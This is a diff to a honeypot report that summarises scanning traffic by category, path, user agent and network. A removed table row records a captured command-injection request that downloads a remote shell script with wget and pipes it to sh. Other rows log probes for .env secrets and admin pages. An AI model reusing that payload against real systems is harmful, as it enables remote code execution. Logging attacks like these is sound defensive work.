@@ -3,7 +3,7 @@ Source addresses are cut to their network. Request bodies and headers are not li
 
 # Honeypot report
 
-Requests: 788. Unreadable lines: 0.
+Requests: 794. Unreadable lines: 0.
 
 ## Bait chain
 
@@ -13,6 +13,12 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Time (UTC) | Network | Method | Path | Category |
 |---|---|---|---|---|
+| 2027-01-01T08:58:06 | 5.252.165.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T08:58:06 | 5.252.165.0/24 | `GET` | `/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest` | Product fingerprinting |
+| 2027-01-01T08:37:40 | 165.101.231.0/24 | `????????????????????GET` | `/admin/config.php` | CMS or admin probe |
+| 2027-01-01T08:35:19 | 194.195.210.0/24 | `` | `????u???q????nL$?pou?????KD???o?6&??m?" ?d#????/?+???????????` | TLS on the HTTP port |
+| 2027-01-01T08:32:17 | 50.116.49.0/24 | `GET` | `/` | Home page visit |
+| 2027-01-01T08:19:45 | 190.2.145.0/24 | `GET` | `/admin/config.php` | CMS or admin probe |
 | 2027-01-01T07:48:27 | 172.105.128.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T07:45:59 | 196.202.38.0/24 | `POST` | `/GponForm/diag_Form?images/` | Other scan |
 | 2027-01-01T07:42:38 | 67.207.87.0/24 | `GET` | `/` | Home page visit |
@@ -27,12 +33,6 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 2027-01-01T06:16:56 | 45.79.181.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T06:06:58 | 54.227.96.0/24 | `GET` | `/` | Home page visit |
 | 2027-01-01T05:27:00 | 199.165.159.0/24 | `` | `PRI * HTTP/2.0` | Other protocol probe |
-| 2027-01-01T05:25:19 | 199.165.159.0/24 | `GET` | `/geoserver/web/` | Product fingerprinting |
-| 2027-01-01T05:24:30 | 199.165.159.0/24 | `GET` | `/favicon.ico` | Home page visit |
-| 2027-01-01T05:22:48 | 199.165.159.0/24 | `GET` | `/webui/` | Product fingerprinting |
-| 2027-01-01T05:21:57 | 199.165.159.0/24 | `GET` | `/` | Home page visit |
-| 2027-01-01T04:37:27 | 192.248.150.0/24 | `GET` | `/` | Home page visit |
-| 2027-01-01T04:35:55 | 199.58.180.0/24 | `GET` | `/shell?cd+/tmp;wget+http://78.154.103.x:13751/panel.sh+-O-?+sh` | Command injection |
 
 ## Attack categories
 
@@ -40,11 +40,11 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 |---|---|
 | Secret hunting (T1552.001) | 209 |
 | Other scan (T1595) | 155 |
-| Home page visit (T1595) | 147 |
-| CMS or admin probe (T1595.003) | 68 |
+| Home page visit (T1595) | 149 |
+| CMS or admin probe (T1595.003) | 70 |
 | Self-identified scanner (T1595) | 62 |
-| Product fingerprinting (T1595.002) | 49 |
-| TLS on the HTTP port (T1595) | 40 |
+| Product fingerprinting (T1595.002) | 50 |
+| TLS on the HTTP port (T1595) | 41 |
 | Other protocol probe (T1595) | 31 |
 | MCP server probe (T1595.003) | 12 |
 | RDP probe (T1595) | 6 |
@@ -56,15 +56,15 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 
 | Path | Requests |
 |---|---|
-| `/` | 168 |
+| `/` | 170 |
 | `/favicon.ico` | 26 |
 | `/boaform/adminformLogout//boaform/admin/login.asp` | 24 |
 | `/api/v1/version` | 10 |
 | `/@vite/client` | 8 |
 | `/.env` | 7 |
 | `????` | 6 |
-| `/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest` | 4 |
-| `/admin/config.php` | 4 |
+| `/admin/config.php` | 6 |
+| `/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest` | 5 |
 | `/api/mcp` | 3 |
 | `/mcp/` | 3 |
 | `/mcp` | 3 |
@@ -77,16 +77,16 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | User agent | Requests |
 |---|---|
 | `Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)` | 414 |
-| `-` | 104 |
+| `-` | 105 |
 | `Mozilla/5.0` | 51 |
-| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 38 |
+| `Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gec` | 39 |
 | `Mozilla/5.0 zgrab/0.x` | 28 |
 | `Mozilla/5.0 (compatible; Infrawatch/1.0; +https://infrawat.ch/)` | 23 |
+| `Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126` | 10 |
 | `Go-http-client/1.1` | 10 |
 | `Mozilla/5.0 (compatible; AssetCollector/0.1)` | 10 |
-| `Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126` | 8 |
+| `xfa1` | 10 |
 | `Mozilla/5.0 (compatible; GenomeCrawlerd/1.0; +https://www.nokia.com/genomecrawle` | 8 |
-| `xfa1` | 8 |
 | `Hello from Palo Alto Networks, find out more about our scans in https://docs-cor` | 7 |
 | `Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/15` | 6 |
 | `Mozilla/5.0 (compatible; Odin; https://docs.getodin.com/)` | 5 |
@@ -102,8 +102,8 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 | 47.242.74.0/24 | 10 |
 | 216.180.246.0/24 | 9 |
 | 149.245.192.0/24 | 9 |
+| 190.2.145.0/24 | 9 |
 | 106.75.65.0/24 | 8 |
-| 190.2.145.0/24 | 8 |
 | 64.205.72.0/24 | 7 |
 | 2.57.17.0/24 | 7 |
 | 103.170.40.0/24 | 7 |
@@ -118,5 +118,5 @@ Networks that requested `/.env`: 3. Networks that sent the bait password: 0 (non
 |---|---|
 | 2026-12-31 | 652 |
 | 2026-12-30 | 72 |
-| 2027-01-01 | 64 |
+| 2027-01-01 | 70 |
 
